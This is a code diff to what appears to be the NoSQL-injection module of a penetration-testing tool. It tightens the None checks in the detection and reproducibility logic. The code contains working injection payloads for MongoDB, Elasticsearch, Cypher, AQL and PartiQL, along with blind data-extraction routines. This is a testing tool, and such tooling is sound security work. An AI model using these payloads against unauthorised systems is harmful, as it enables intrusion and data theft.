@@ -454,15 +454,17 @@ def _boolean(truthy, falsy):
     content divergence - i.e. the payload reached and influenced the back-end - else None"""
 
     truePage = truthy()
-    if not truePage or _isError(truePage):      # an error/blocked response is never a valid template
+    if truePage is None or _isError(truePage):      # an error/blocked response is never a valid template
         return None
-    if _ratio(truePage, truthy()) <= UPPER_RATIO_BOUND:     # the TRUE side must independently reproduce
+    truePage2 = truthy()
+    if truePage2 is None or _isError(truePage2) or _ratio(truePage, truePage2) <= UPPER_RATIO_BOUND:     # the TRUE side must independently reproduce
         return None
 
     falsePage = falsy()
-    if not falsePage or _isError(falsePage):    # a false-side error must not pass as "divergence"
+    if falsePage is None or _isError(falsePage):    # a false-side error must not pass as "divergence"
         return None
-    if _ratio(falsePage, falsy()) <= UPPER_RATIO_BOUND:     # the FALSE side must independently reproduce too
+    falsePage2 = falsy()
+    if falsePage2 is None or _isError(falsePage2) or _ratio(falsePage, falsePage2) <= UPPER_RATIO_BOUND:     # the FALSE side must independently reproduce too
         return None
 
     # with an explicit user oracle (--string/--not-string/--regexp), require the true page to classify
@@ -480,9 +482,10 @@ def _reproduced(sendFn):
     None when it is unusable or not reproducible. Used to calibrate the false model each content vector
     carries so extraction classifies bits relative to BOTH models (else extraction is disabled)."""
     p1 = sendFn()
-    if not p1 or _isError(p1):
+    if p1 is None or _isError(p1):
         return None
-    if _ratio(p1, sendFn()) <= UPPER_RATIO_BOUND:
+    p2 = sendFn()
+    if p2 is None or _isError(p2) or _ratio(p1, p2) <= UPPER_RATIO_BOUND:
         return None
     return p1
 
@@ -490,7 +493,7 @@ def _proven(truthy, falsy, twin):
     """Same as _boolean(), while requiring that a further (textually different) pair acts the same"""
 
     template = _boolean(truthy, falsy)
-    return template if template and evaluated(template, falsy() or "", twin, _isError) else None
+    return template if template is not None and evaluated(template, falsy() or "", twin, _isError) else None
 
 def _provenBreakout(place, parameter, truePayload, falsePayload, template):
     """Same as _proven() for payloads with a break-out, where `template` takes the operands of a comparison"""
@@ -505,8 +508,8 @@ def _detectMongo(place, parameter):
     # $ne (matches everything) vs $in [sentinel] (matches nothing); $gt '' (matches any string) is a
     # fallback always-true for apps that filter $ne but not the comparison operators
     falsy = lambda: _fetch(place, parameter, "$in", NOSQL_SENTINEL, isArray=True)
-    return _proven(lambda: _fetch(place, parameter, "$ne", NOSQL_SENTINEL), falsy, lambda: (_fetch(place, parameter, "$nin", randomStr(10), isArray=True), _fetch(place, parameter, "$eq", randomStr(10)))) \
-        or _proven(lambda: _fetch(place, parameter, "$gt", ""), falsy, lambda value="!": (_fetch(place, parameter, "$gte", value + randomStr(5)), _fetch(place, parameter, "$lt", value + randomStr(5))))
+    template = _proven(lambda: _fetch(place, parameter, "$ne", NOSQL_SENTINEL), falsy, lambda: (_fetch(place, parameter, "$nin", randomStr(10), isArray=True), _fetch(place, parameter, "$eq", randomStr(10))))
+    return template if template is not None else _proven(lambda: _fetch(place, parameter, "$gt", ""), falsy, lambda value="!": (_fetch(place, parameter, "$gte", value + randomStr(5)), _fetch(place, parameter, "$lt", value + randomStr(5))))
 
 def _detectES(place, parameter):
     # '*' (matches everything) vs a literal sentinel (matches nothing) is a cheap FIRST-PASS trigger,
@@ -534,7 +537,7 @@ def _detectNumeric(place, parameter):
         return None
 
     template = _provenBreakout(place, parameter, "%s OR 1=1" % value, "%s AND 1=2" % value, "-1 OR %s>%s")
-    if template:
+    if template is not None:
         # CRITICAL: `OR 1=1`/`AND 1=2` is IDENTICAL to classic SQL injection, so a bare divergence here
         # is AMBIGUOUS - a plain SQL-injectable numeric parameter diverges exactly the same way. It is a
         # NoSQL finding ONLY when an engine-SPECIFIC primitive (one no SQL back-end implements) ALSO
@@ -554,7 +557,7 @@ def _detectNumeric(place, parameter):
         return dbms, template, "%s OR 1=1" % value
 
     template = _provenBreakout(place, parameter, "%s || 1==1" % value, "%s && 1==2" % value, "-1 || %s>%s")
-    if template:
+    if template is not None:
         # AQL `||`/`&&`/`==`; a PIPES_AS_CONCAT SQL engine can partly mimic `||`, so require a positive
         # AQL-specific primitive from the battery (functions SQL lacks: two-arg LIKE, CONTAINS, LENGTH, REGEX_TEST)
         if _confirmBattery(place, parameter,
@@ -571,7 +574,7 @@ def _detectError(place, parameter):
     normal = _fetchValue(place, parameter, original)
     broken = _fetchValue(place, parameter, original + "'")
 
-    if not normal or not broken or _ratio(normal, broken) >= UPPER_RATIO_BOUND:   # None broken -> no crash on .lower()
+    if normal is None or broken is None or _ratio(normal, broken) >= UPPER_RATIO_BOUND:   # None broken -> no crash on .lower()
         return None
 
     for engine, tokens in ERROR_SIGNATURES:
@@ -861,7 +864,7 @@ def _enumDump(place, parameter, makePayload, keysExpr, valueExpr):
     # is DISABLED (return None) - it must never run _enumField with falseModel=None in a live dump.
     template = _reproduced(lambda: _fetchValue(place, parameter, makePayload(keysExpr(0), ".*")))
     falseModel = _reproduced(lambda: _fetchValue(place, parameter, makePayload(keysExpr(0), NOSQL_SENTINEL)))
-    if not template or not falseModel or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
+    if template is None or falseModel is None or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
         logger.debug("NoSQL dump disabled: true and false responses are not reliably distinguishable")
         return None
 
@@ -898,7 +901,7 @@ def _cypherDump(place, parameter):
     # session-expired / soft-WAF page) leans to NEITHER and is INCONCLUSIVE, never fabricated as "exists".
     absentModel = _reproduced(lambda: fetch("%s' OR '1'='2" % NOSQL_SENTINEL))
     presentModel = _reproduced(lambda: fetch("%s' OR '1'='1" % NOSQL_SENTINEL))
-    if not absentModel or not presentModel or _ratio(presentModel, absentModel) > UPPER_RATIO_BOUND:
+    if absentModel is None or presentModel is None or _ratio(presentModel, absentModel) > UPPER_RATIO_BOUND:
         return None                                     # not separable / not usable -> cannot dump safely
 
     # a numeric condition opens no string, so balance the app's trailing quote with a tautology; `exists`
@@ -973,7 +976,7 @@ def _partiqlValue(place, parameter, bind, field):
     # classified relative to BOTH models; without it a session-expired/soft-WAF page would become a false
     # bit. Cannot calibrate both -> disable extraction rather than one-side.
     falseModel = _reproduced(lambda: fetch("%s' OR '1'='2" % NOSQL_SENTINEL))
-    if not template or not falseModel or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
+    if template is None or falseModel is None or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
         return None
 
     truth = lambda value: _contentBit(lambda v: fetch("%s' OR %s%s >= '%s" % (NOSQL_SENTINEL, bind, field, quote(v))), value, template, falseModel)
@@ -1085,7 +1088,7 @@ def _resolve(place, parameter, key):
     field = "u.%s" % key
 
     template = _detectMongo(place, parameter)
-    if template:
+    if template is not None:
         falseModel = _reproduced(lambda: _fetch(place, parameter, "$in", NOSQL_SENTINEL, isArray=True))   # matches nothing
         return Vector(_fingerprintMongo(place, parameter),
                       lambda value: _fetch(place, parameter, "$regex", value),
@@ -1094,7 +1097,7 @@ def _resolve(place, parameter, key):
                       template=template, bypass='{"$ne": null}', falseModel=falseModel)
 
     template = _detectES(place, parameter)
-    if template:
+    if template is not None:
         falseModel = _reproduced(lambda: _fetchValue(place, parameter, NOSQL_SENTINEL))                   # literal sentinel matches nothing
         return Vector(_fingerprintLucene(place, parameter),
                       lambda value: _fetchValue(place, parameter, value),
@@ -1103,7 +1106,7 @@ def _resolve(place, parameter, key):
                       template=template, bypass='*', falseModel=falseModel, tail=".{%d}")       # Note: implicitly anchored, without support for '$'
 
     template = _detectCypher(place, parameter)
-    if template:
+    if template is not None:
         constraint = _constraint(place, parameter)
 
         # Neo4j Cypher, Couchbase N1QL and DynamoDB PartiQL all share the ' OR '1'='1 break-out - which
@@ -1151,7 +1154,7 @@ def _resolve(place, parameter, key):
                                              lambda i: "keys(u)[%d]" % i, lambda n: "toString(u[%s])" % _propLiteral(n)))
 
     template = _detectAQL(place, parameter)
-    if template:
+    if template is not None:
         # ArangoDB AQL and MongoDB $where (server-side JavaScript) both satisfy the ' || '1'=='1
         # break-out; tell them apart by which regexp-match primitive holds - AQL '=~' or a JS /re/.test().
         # Attribute a back-end ONLY on a positive primitive; if NEITHER confirms, don't default to
@@ -1162,7 +1165,7 @@ def _resolve(place, parameter, key):
                 bound = _binding(place, parameter, lambda _: _confirm(place, parameter, "%s' || (%strue) || '1'=='2" % (NOSQL_SENTINEL, _), "%s' || (%sfalse) || '1'=='2" % (NOSQL_SENTINEL, _)), "==", "&&", prefix="this.")
                 whereTemplate = _fetchValue(place, parameter, "%s' || (%sthis.%s) || '1'=='2" % (NOSQL_SENTINEL, bound, key))
                 whereFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' || (%sthis.%s&&/%s/.test(this.%s)) || '1'=='2" % (NOSQL_SENTINEL, bound, key, NOSQL_SENTINEL, key)))
-                if whereFalse and _ratio(whereTemplate, whereFalse) >= UPPER_RATIO_BOUND:
+                if whereFalse is not None and _ratio(whereTemplate, whereFalse) >= UPPER_RATIO_BOUND:
                     whereFalse = None       # Note: no such field (i.e. its name differs from the name of parameter), hence there is nothing to extract
                 return Vector("MongoDB ($where)",
                               lambda value: _fetchValue(place, parameter, value),
